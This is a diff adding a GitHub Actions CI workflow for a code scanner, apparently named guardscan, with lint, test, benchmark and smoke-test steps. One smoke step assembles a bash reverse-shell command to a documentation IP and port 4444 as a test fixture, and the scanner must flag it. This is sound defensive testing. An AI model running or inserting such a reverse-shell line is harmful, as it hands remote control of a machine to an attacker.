@@ -1,0 +1,51 @@
+name: ci
+
+on:
+  push:
+  pull_request:
+
+permissions:
+  contents: read
+
+jobs:
+  test:
+    name: ${{ matrix.os }} / py${{ matrix.python }}
+    runs-on: ${{ matrix.os }}
+    strategy:
+      fail-fast: false
+      matrix:
+        os: [ubuntu-latest, macos-latest, windows-latest]
+        python: ["3.12", "3.14"]
+    defaults:
+      run:
+        shell: bash
+    env:
+      UV_PYTHON: ${{ matrix.python }}
+      PYTHONUTF8: "1"
+    steps:
+      - uses: actions/checkout@v4
+      - uses: astral-sh/setup-uv@v6
+        with:
+          python-version: ${{ matrix.python }}
+          enable-cache: true
+      - name: Install
+        run: uv sync --locked
+      - name: Lint
+        run: |
+          uv run ruff check src tests
+          uv run ruff format --check src tests
+      - name: Tests (incl. POSIX-only tests on Linux/macOS)
+        run: uv run pytest
+      - name: Benchmark (1,000 files; CI bounds cold < 20 s, warm < 4 s)
+        run: uv run pytest -m bench -s
+      - name: Smoke - clean corpus must exit 0 with zero findings
+        run: |
+          GUARDSCAN_HOME="$RUNNER_TEMP/gshome" uv run guardscan src/guardscan/gate/corpus_clean --json -q --fail-on low > smoke.json
+          uv run python -c "import json; d = json.load(open('smoke.json')); assert d['findings'] == [], d['findings']; print(d['summary'])"
+      - name: Smoke - bare `guardscan` scans the current directory
+        run: |
+          mkdir -p "$RUNNER_TEMP/proj" && cd "$RUNNER_TEMP/proj"
+          # assembled at runtime so the repository itself never contains the indicator line
+          printf '%s%s\n' 'bash -i >& /dev/' 'tcp/192.0.2.1/4444 0>&1' > x.sh
+          set +e; GUARDSCAN_HOME="$RUNNER_TEMP/gshome" uv run --project "$GITHUB_WORKSPACE" guardscan -q; code=$?; set -e
+          test "$code" -eq 1
